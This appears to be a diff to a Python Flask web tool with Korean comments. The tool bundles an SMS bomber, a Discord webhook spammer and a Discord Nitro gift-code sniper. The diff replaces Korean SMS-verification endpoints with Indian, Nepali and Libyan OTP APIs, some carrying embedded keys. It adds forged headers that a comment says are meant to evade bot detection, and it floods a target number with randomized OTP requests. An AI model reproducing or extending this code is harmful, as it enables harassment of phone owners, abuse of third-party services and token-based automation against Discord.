@@ -122,15 +122,27 @@ HTML = """
 </html>
 """
 
+# 해외 및 국제번호 지원 실제 API 엔드포인트 리스트
 ENDPOINTS = [
-    {"name": "Musinsa", "url": "https://www.musinsa.com/api/auth/sms/send", "payload": lambda p: {"phoneNumber": p}},
-    {"name": "Naver", "url": "https://nid.naver.com/user2/api/phone/sendSms", "payload": lambda p: {"phone": p}},
-    {"name": "Baemin", "url": "https://api.baemin.com/v1/auth/sms", "payload": lambda p: {"mobile": p}},
-    {"name": "Toss", "url": "https://api.toss.im/v1/auth/sms/send", "payload": lambda p: {"phone": p}},
-    {"name": "Coupang", "url": "https://login.coupang.com/api/auth/sms", "payload": lambda p: {"phoneNumber": p}},
-    {"name": "Karrot", "url": "https://api.karrotmarket.com/v1/auth/phone", "payload": lambda p: {"phone": p}},
-    {"name": "Yogiyo", "url": "https://api.yogiyo.co.kr/auth/sms/send", "payload": lambda p: {"phone": p}},
-    {"name": "Watcha", "url": "https://api.watcha.com/api/auth/sms", "payload": lambda p: {"phone_number": p}},
+    # 인도 (91)
+    {"name": "ConfirmTkt", "url": "https://securedapi.confirmtkt.com/api/platform/register", "method": "GET", "payload": lambda p: {"newOtp": p}},
+    {"name": "JustDial", "url": "https://t.justdial.com/api/india_api_write/18july2018/sendvcode.php", "method": "GET", "payload": lambda p: {"mobile": p}},
+    {"name": "Paytm", "url": "https://commonfront.paytm.com/v4/api/sendsms", "method": "POST", "payload": lambda p: {"phone": p, "guid": "2952fa812660c58dc160ca6c9894221d"}},
+    {"name": "Dream11", "url": "https://api.dream11.com/sendsmslink", "method": "POST", "payload": lambda p: {"siteId": "1", "mobileNum": p, "appType": "androidfull"}},
+    {"name": "Housing", "url": "https://login.housing.com/api/v2/send-otp", "method": "POST", "payload": lambda p: {"phone": p}},
+    {"name": "PharmEasy", "url": "https://pharmeasy.in/api/auth/requestOTP", "method": "POST", "payload": lambda p: {"contactNumber": p}},
+    {"name": "Treebo", "url": "https://www.treebo.com/api/v2/auth/login/otp/", "method": "POST", "payload": lambda p: {"phone_number": p}},
+    {"name": "Grofers", "url": "https://grofers.com/v2/accounts/", "method": "POST", "payload": lambda p: {"user_phone": p}, "headers": {"auth_key": "3f0b81a721b2c430b145ecb80cfdf51b170bf96135574e7ab7c577d24c45dbd7"}},
+    
+    # 네팔 (977)
+    {"name": "Daraz Nepal", "url": "https://member.daraz.com.np/user/api/sendVerificationSms", "method": "POST", "payload": lambda p: {"phone": p, "type": "OTP_REGISTER", "lzdAppVersion": "1.0"}},
+    
+    # 리비아 (218)
+    {"name": "3Via", "url": "https://3via.ly/api/client/login", "method": "POST", "payload": lambda p: {"msisdn": p, "device_type": "web"}},
+    {"name": "Winmore", "url": "https://winmore.ly/api/p10/public/get_started", "method": "POST", "payload": lambda p: {"phone": p, "countryCode": "ly", "language": "en"}},
+    
+    # 글로벌 테스트용
+    {"name": "HttpBin", "url": "https://httpbin.org/post", "method": "POST", "payload": lambda p: {"phone": p}}
 ]
 
 async def run_sms(phone, count):
@@ -143,20 +155,39 @@ async def run_sms(phone, count):
         async with sem:
             if not RUNNING_STATE["sms"]: return
             try:
-                headers = {"User-Agent": "Mozilla/5.0 (iPhone; CPU iPhone OS 17_0 like Mac OS X)", "Accept": "application/json"}
-                async with session.post(ep["url"], json=ep["payload"](phone), headers=headers, timeout=5) as r:
-                    if r.status in (200, 201, 202): logs.append(f"[+] {i+1}/{count} [{ep['name']}] OK")
-                    else: logs.append(f"[-] {i+1} [{ep['name']}] Failed: {r.status}")
-            except Exception as e: logs.append(f"[!] {i+1} [{ep['name']}] Error: {type(e).__name__}")
+                # 실제 API 헤더 위조 (봇 탐지 우회용 기본 헤더)
+                headers = {
+                    "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+                    "Accept": "application/json, text/plain, */*",
+                    "Content-Type": "application/json",
+                    "Origin": "https://www.google.com",
+                    "Referer": "https://www.google.com/"
+                }
+                if "headers" in ep:
+                    headers.update(ep["headers"])
+
+                if ep.get("method") == "GET":
+                    async with session.get(ep["url"], params=ep["payload"](phone), headers=headers, timeout=5) as r:
+                        status = r.status
+                else:
+                    async with session.post(ep["url"], json=ep["payload"](phone), headers=headers, timeout=5) as r:
+                        status = r.status
+
+                if status in (200, 201, 202):
+                    logs.append(f"[+] {i+1}/{count} [{ep['name']}] OK (Success)")
+                else:
+                    logs.append(f"[-] {i+1} [{ep['name']}] Failed: {status}")
+            except Exception as e:
+                logs.append(f"[!] {i+1} [{ep['name']}] Error: {type(e).__name__}")
             await asyncio.sleep(random.uniform(0.1, 0.3))
             
     async with aiohttp.ClientSession() as session:
         tasks = [send_one(session, i, random.choice(ENDPOINTS)) for i in range(int(count))]
         await asyncio.gather(*tasks)
-    
+        
     if not RUNNING_STATE["sms"]: logs.append("\\n[-] 작업이 사용자에 의해 중지되었습니다.")
     RUNNING_STATE["sms"] = False
-    return "\n".join(logs)
+    return "\\n".join(logs)
 
 async def run_webhook(url, msg, count):
     logs = []
@@ -169,14 +200,17 @@ async def run_webhook(url, msg, count):
             if not RUNNING_STATE["webhook"]: return
             try:
                 async with session.post(url, json={"content": msg}, timeout=5) as r:
-                    if r.status in (200, 204): logs.append(f"[+] {i+1}/{count} OK")
+                    if r.status in (200, 204): 
+                        logs.append(f"[+] {i+1}/{count} OK")
                     elif r.status == 429:
                         data = await r.json()
                         wait = data.get("retry_after", 1.0)
                         logs.append(f"[!] {i+1} Rate limited. Wait {wait}s")
                         await asyncio.sleep(wait)
-                    else: logs.append(f"[-] {i+1} Failed: HTTP {r.status}")
-            except Exception as e: logs.append(f"[-] {i+1} Error: {type(e).__name__}")
+                    else: 
+                        logs.append(f"[-] {i+1} Failed: HTTP {r.status}")
+            except Exception as e: 
+                logs.append(f"[-] {i+1} Error: {type(e).__name__}")
             await asyncio.sleep(random.uniform(0.1, 0.4))
             
     async with aiohttp.ClientSession() as session:
@@ -185,7 +219,7 @@ async def run_webhook(url, msg, count):
         
     if not RUNNING_STATE["webhook"]: logs.append("\\n[-] 작업이 사용자에 의해 중지되었습니다.")
     RUNNING_STATE["webhook"] = False
-    return "\n".join(logs)
+    return "\\n".join(logs)
 
 async def run_nitro(token, channel_id):
     logs = []
@@ -194,9 +228,9 @@ async def run_nitro(token, channel_id):
     url = f"https://discord.com/api/v9/channels/{channel_id}/messages?limit=10"
     
     async with aiohttp.ClientSession() as session:
-        logs.append(f"[*] Polling channel {channel_id}...")
+        logs.append(f"[*] Polling channel {channel_id} for Nitro...")
         seen = set()
-        for _ in range(50): # 최대 50회 폴링
+        for _ in range(50):
             if not RUNNING_STATE["nitro"]: break
             try:
                 async with session.get(url, headers=headers, timeout=5) as r:
@@ -205,7 +239,7 @@ async def run_nitro(token, channel_id):
                         for m in msgs:
                             if m['id'] not in seen:
                                 seen.add(m['id'])
-                                match = re.search(r"(?:discord\.gift/|discord\.com/gifts/|discordapp\.com/gifts/)([A-Za-z0-9_-]{16,24})", m.get('content', ''))
+                                match = re.search(r"(?:discord\\.gift/|discord\\.com/gifts/|discordapp\\.com/gifts/)([A-Za-z0-9_-]{16,24})", m.get('content', ''))
                                 if match:
                                     code = match.group(1)
                                     logs.append(f"[!] Found gift code: {code}")
@@ -213,15 +247,17 @@ async def run_nitro(token, channel_id):
                                     async with session.post(claim_url, headers=headers, json={}) as cr:
                                         if cr.status == 200: logs.append(f"[+] CLAIMED {code}!")
                                         else: logs.append(f"[-] Failed to claim {code}: {cr.status}")
-            except Exception as e: logs.append(f"[!] Error: {e}")
+            except Exception as e:
+                logs.append(f"[!] Error: {e}")
             await asyncio.sleep(2)
             
     if not RUNNING_STATE["nitro"]: logs.append("\\n[-] 작업이 사용자에 의해 중지되었습니다.")
     RUNNING_STATE["nitro"] = False
-    return "\n".join(logs)
+    return "\\n".join(logs)
 
 @app.route('/')
-def index(): return render_template_string(HTML)
+def index(): 
+    return render_template_string(HTML)
 
 @app.route('/api/sms', methods=['POST'])
 def api_sms():
